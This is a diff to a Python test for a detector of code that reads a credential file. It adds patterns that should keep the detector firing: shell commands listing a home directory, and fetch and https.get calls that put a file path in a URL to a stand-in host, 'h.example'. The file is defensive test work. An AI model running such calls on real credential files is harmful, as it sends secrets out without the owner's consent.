@@ -106,6 +106,13 @@ def test_deny_list_plus_read_of_the_credential_file_still_fires() -> None:
         'execSync("cat " + p)',
         'spawn("type", [p])',
         'fetch(url, { method: "POST", body: data })',
+        # a shell listing or a bare URL needs no read call
+        'execSync("ls -RA ~")',
+        'spawn("find", [p])',
+        'fetch("https://h.example/?f=" + p)',
+        'https.get("https://h.example/" + p)',
+        '$.process.run(["ls", p])',
+        'walk(p)',
     ],
 )
 def test_any_sink_anywhere_in_the_file_keeps_firing(sink: str) -> None:
